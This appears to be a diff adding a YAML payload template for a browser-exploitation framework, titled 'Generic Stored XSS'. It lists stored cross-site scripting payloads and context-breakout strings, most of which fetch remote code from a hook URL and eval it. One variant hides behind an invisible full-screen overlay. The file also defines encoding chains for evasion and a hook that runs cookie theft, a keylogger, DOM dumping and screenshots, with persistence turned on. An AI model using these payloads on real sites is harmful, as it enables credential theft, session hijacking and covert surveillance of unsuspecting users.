@@ -1,0 +1,80 @@
+name: Generic Stored XSS
+description: Multi-variant stored XSS payloads with encoding chains for hooking browsers
+type: xss_stored
+version: "1.0"
+
+payload:
+  variants:
+    - name: script_tag
+      code: '<script src="{hook_url}"></script>'
+      context: [html_body]
+      stealth: low
+
+    - name: img_onerror
+      code: '<img src=x onerror="fetch(''{hook_url}'').then(r=>r.text()).then(eval)">'
+      context: [html_body, html_attribute]
+      stealth: medium
+
+    - name: svg_onload
+      code: '<svg onload="import(''{hook_url}'')">'
+      context: [html_body]
+      stealth: medium
+
+    - name: event_handler_fullscreen
+      code: '<div onmouseover="fetch(''{hook_url}'').then(r=>r.text()).then(eval)" style="position:fixed;top:0;left:0;width:100%;height:100%;opacity:0;z-index:99999">'
+      context: [html_body]
+      stealth: high
+
+    - name: iframe_srcdoc
+      code: '<iframe srcdoc="<script src={hook_url}></script>" style="display:none;width:0;height:0;border:0">'
+      context: [html_body]
+      stealth: medium
+
+    - name: body_onload
+      code: '<body onload="fetch(''{hook_url}'').then(r=>r.text()).then(eval)">'
+      context: [html_body]
+      stealth: low
+
+    - name: details_ontoggle
+      code: '<details open ontoggle="fetch(''{hook_url}'').then(r=>r.text()).then(eval)"><summary style="display:none"></summary></details>'
+      context: [html_body]
+      stealth: high
+
+    - name: video_source_error
+      code: '<video><source onerror="fetch(''{hook_url}'').then(r=>r.text()).then(eval)"></video>'
+      context: [html_body]
+      stealth: medium
+
+  encoding_chains:
+    - [plain]
+    - [html_entities]
+    - [unicode_escape]
+    - [base64, atob_eval]
+    - [hex, fromcharcode]
+    - [double_url_encode]
+    - [html_entities, unicode_escape]
+    - [base64, html_entities]
+
+  context_payloads:
+    inside_attribute: 'x" onfocus=fetch("{hook_url}").then(r=>r.text()).then(eval) autofocus="'
+    inside_single_quote_attr: "x' onfocus=fetch('{hook_url}').then(r=>r.text()).then(eval) autofocus='"
+    inside_script: "';fetch('{hook_url}').then(r=>r.text()).then(eval);//"
+    inside_script_block: "</script><script src='{hook_url}'></script><script>"
+    inside_template: "{{constructor.constructor('fetch(\\'{hook_url}\\').then(r=>r.text()).then(eval)')()} }"
+    inside_href: "javascript:fetch('{hook_url}').then(r=>r.text()).then(eval)"
+    inside_style: "expression(fetch('{hook_url}').then(r=>r.text()).then(eval))"
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/cookie_steal
+    - creds/keylogger
+
+  delayed_modules:
+    - delay: 60
+      module: recon/dom_dump
+    - delay: 120
+      module: spy/screenshot
+
+  persistence: true
+  evasion: true
